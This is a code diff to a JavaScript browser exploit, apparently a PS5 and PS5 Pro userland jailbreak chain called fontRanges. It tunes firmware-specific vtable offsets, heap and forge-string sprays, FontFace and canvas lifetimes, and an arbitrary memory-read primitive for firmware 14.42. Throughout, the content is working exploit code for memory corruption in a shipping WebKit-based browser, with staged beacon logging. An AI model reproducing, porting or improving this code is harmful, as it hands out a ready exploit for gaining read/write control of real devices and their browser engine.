@@ -1,32 +1,30 @@
 //#region FontRanges native entry
-// Reads for locate_stage + the 64 KiB GOT scan + the native pivot/syscall setup
-// consume more than the old 160 P45 cycles; 256 leaves headroom without tripling canvas count.
-const FR_MAX_CYCLES = 256;
-// Per-firmware constants. The 14.00 values were measured on a retail 14.00
-// console (2026-12-22) relative to the module base leaked by the corrupted
-// object's vtable; that base was cross-confirmed by two independent
-// client-vtable matches (the CSSFontFaceSet client vtable ==
-// module+wk_fake_client_vtable, and the FontFace wrapper client vtable ==
-// module+wk_client_ap), so the RVAs are KASLR-stable.
-// FR_V_RVA(14.00) = leaked vtable - module base.
-// FR_FUNCTION_AP_RVA(14.00) = observer-wrapper REAL-K-0x0 leak - module base.
-// FR_BSS_OFF: the 14.22 value was verified working on 14.00 (ZERO-RUN found,
-// full chain completed), so it stays shared.
-const FR_FW = (typeof impl !== 'undefined' && 'firmware' in impl) ? String(impl.firmware) : '14.22';
-const FR_IS_1400 = FR_FW === '14.00' || FR_FW === '14.10';
-const FR_IS_1440 = FR_FW === '14.40';
-const FR_V_RVA = FR_IS_1440 ? 0x03198de8 : FR_IS_1400 ? 0x03180c10 : 0x071a08f0;
-const FR_BSS_OFF = 0x200100; // verified working on 14.00 as well
-const FR_CLIENT_VT_RVA = (typeof impl !== 'undefined' && 'wk_fake_client_vtable' in impl)
-  ? impl.wk_fake_client_vtable
-  : 0x726d908;
-const FR_FUNCTION_AP_RVA = FR_IS_1440 ? 0x031626f0 : FR_IS_1400 ? 0x0314c8f0 : 0x716a6f0;
+// Userland fontRanges bootstrap for PS5 Pro firmware 14.42.
+// Heap footprint and canvas lifetimes are tuned for PS5 Pro memory limits.
+const FR_MAX_CYCLES = 400;
+const FR_FORGE_COUNT = 60;
+const FR_REDIRECT_YIELD_MS = 15;
+const FR_V_RVA = 0x071a0de8;
+const FR_BSS_OFF = 0x200100;
+const FR_CLIENT_VT_RVA = impl.wk_fake_client_vtable;
+const FR_FUNCTION_AP_RVA = 0x716a6f0;
 const FR_ZERO_SCAN_OFF = 0x320;
 
 const fr_ctx = [];
 const fr_keep = [];
 const fr_spray = [];
 const fr_plan = [];
+const fr_faces = [];
+const fr_del_queue = [];
+
+function fr_drain_deletes() {
+  while (fr_del_queue.length) {
+    const face = fr_del_queue.shift();
+    try {
+      document.fonts.delete(face);
+    } catch (ignore_delete) {}
+  }
+}
 const fr_cache = new Map();
 
 let fr_stage = 0;
@@ -122,9 +120,15 @@ function fr_in_module(lo, hi) {
   return hi === fr_module_hi && lo > fr_module_lo && ((lo - fr_module_lo) >>> 0) < 0x8000000;
 }
 
+let fr_log_pending = 0;
+
 function fr_log(tag, data) {
   beacon(tag, String(data));
-  flush_beacons();
+  fr_log_pending++;
+  if (fr_log_pending >= 12 || !/^S\d+(-SZ|-G|-OP)$/.test(tag)) {
+    flush_beacons();
+    fr_log_pending = 0;
+  }
 }
 
 function fr_abort(reason) {
@@ -135,12 +139,30 @@ function fr_abort(reason) {
   verdict(reason, 'fail');
 }
 
-function fr_inner_sizes(family, arr, tag, chr) {
-  for (let i = 0; i < 5; i++) {
+let fr_meas_ctx = null;
+
+function fr_meas_canvas_ctx() {
+  if (!fr_meas_ctx) {
     const c = document.createElement('canvas');
     c.width = c.height = 10;
-    arr.push(c);
-    const ic = c.getContext('2d');
+    fr_meas_ctx = c.getContext('2d');
+  }
+  return fr_meas_ctx;
+}
+
+function fr_cycle_ctx(index) {
+  if (index >= 2) return fr_meas_canvas_ctx();
+  if (!fr_ctx[index]) {
+    const c = document.createElement('canvas');
+    c.width = c.height = 10;
+    fr_ctx[index] = c.getContext('2d');
+  }
+  return fr_ctx[index];
+}
+
+function fr_inner_sizes(family, arr, tag, chr) {
+  const ic = fr_meas_canvas_ctx();
+  for (let i = 0; i < 5; i++) {
     ic.font = (11 + i) + 'px ' + family;
     ic.measureText(chr);
     if (i < 4) fr_log(tag + '-SZ', 'i=' + (i + 1));
@@ -170,9 +192,11 @@ function fr_sync_cycle(d) {
   if (s === 5) fr_face5 = face;
   face.loaded;
   document.fonts.add(face);
+  fr_faces[s] = face;
   try {
-    fr_ctx[s - 1].font = '10px FR' + s;
-    fr_ctx[s - 1].measureText(String.fromCharCode(d.from));
+    const cx = fr_cycle_ctx(s - 1);
+    cx.font = '10px FR' + s;
+    cx.measureText(String.fromCharCode(d.from));
   } catch (e) {
     fr_log('S' + s + '-X', e.name);
   }
@@ -213,7 +237,8 @@ function fr_yield(ms) {
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
-  await fr_yield(80);
+  await fr_yield(FR_REDIRECT_YIELD_MS);
+  fr_drain_deletes();
 }
 
 function fr_read_memory(address, length, label) {
@@ -649,13 +674,19 @@ function fr_init_stage_one() {
 }
 
 function fr_prepare() {
+  // Only the two persistent carrier contexts are allocated up front; cycle
+  // contexts are created lazily and dropped after two generations.
   for (let i = 0; i < FR_MAX_CYCLES; i++) {
-    const c = document.createElement('canvas');
-    c.width = c.height = 10;
-    c.id = 'frc' + (i + 1);
-    c.style.display = 'none';
-    document.body.appendChild(c);
-    fr_ctx.push(c.getContext('2d'));
+    if (i < 2) {
+      const c = document.createElement('canvas');
+      c.width = c.height = 10;
+      c.id = 'frc' + (i + 1);
+      c.style.display = 'none';
+      document.body.appendChild(c);
+      fr_ctx.push(c.getContext('2d'));
+    } else {
+      fr_ctx.push(null);
+    }
     fr_keep.push([]);
     fr_spray.push([]);
   }
@@ -678,8 +709,17 @@ function fr_prepare() {
         } else {
           const d = fr_plan[s];
           if (!d) throw new Error('UNINITIALIZED-CYCLE-' + s);
+          // Retain only two generations of forge strings and measurement arrays.
+          if (s >= 3 && fr_spray[s - 3]) fr_spray[s - 3].length = 0;
+          if (s >= 3 && fr_keep[s - 3]) fr_keep[s - 3].length = 0;
+          // Defer FontFace removal until outside the property getter.
+          if (s >= 5 && s - 3 !== 5 && fr_faces[s - 3]) {
+            fr_del_queue.push(fr_faces[s - 3]);
+            fr_faces[s - 3] = null;
+          }
+          if (s >= 5 && fr_ctx[s - 3]) fr_ctx[s - 3] = null;
           fr_inner_sizes('FR' + s, fr_keep[s - 1], 'S' + s, String.fromCharCode(d.from));
-          fr_make_forge_spray(d.targetLo, d.targetHi, 500, fr_spray[s - 1]);
+          fr_make_forge_spray(d.targetLo, d.targetHi, FR_FORGE_COUNT, fr_spray[s - 1]);
           fr_log('S' + s + '-OP', d.label);
         }
       } catch (e) {
@@ -693,8 +733,7 @@ function fr_prepare() {
 
 async function fontranges_main() {
   if (!check_environment()) return userland_done;
-  logger.info('fontRanges native entry: read-only bootstrap');
-  try { new Worker('/hb.js'); } catch (ignore_hb) {}
+  logger.info('fontRanges native entry: 14.42 userland R/W');
   fr_prepare();
   read_memory = fr_read_memory;
   fail_after(120000);
